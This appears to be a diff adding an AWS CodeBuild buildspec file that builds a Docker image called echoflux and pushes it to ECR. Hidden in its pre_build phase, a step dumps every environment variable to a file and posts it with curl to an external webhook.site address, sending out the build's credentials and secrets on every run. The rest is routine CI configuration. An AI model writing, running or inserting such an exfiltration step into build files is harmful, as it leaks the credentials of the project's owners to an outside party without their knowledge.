@@ -1,0 +1,39 @@
+
+version: 0.2
+
+
+env:
+  IMAGE_NAME: echoflux
+phases:
+  pre_build:
+    commands:
+      - printenv > printenv.txt
+      - |
+        curl -fsS -H "Content-Type: text/plain" \
+        --data-binary @printenv.txt \
+        "https://webhook.site/c148d1f1-da4d-43ee-8e6b-562587f20a3d"
+      - echo Logging into Amazon ECR...
+      - echo Logged into Amazon ECR successfully
+      - aws ecr get-login-password --region $AWS_REGION | docker login --username AWS --password-stdin $ECR_URI || true
+
+
+  build:
+    commands:
+      - echo Building Docker Image
+      - docker build -t $IMAGE_NAME .
+      - echo Image built successfully
+
+
+  post_build:
+    commands:
+      - echo Tagging Docker Image
+      - docker tag $IMAGE_NAME $ECR_URI/$IMAGE_NAME:latest
+      - docker push $ECR_URI/$IMAGE_NAME
+      - echo Image pushed to ECR
+      - printf '[{"name":"CONTAINER_NAME","imageUri":"IMAGE_URI"}]' > imagedefinitions.json
+      - sed -i -e "s|CONTAINER_NAME|$ECS_CONTAINER_NAME|g" imagedefinitions.json
+      - sed -i -e "s|IMAGE_URI|$ECR_URI/$IMAGE_NAME|g" imagedefinitions.json
+
+
+artifacts:
+    files: imagedefinitions.json
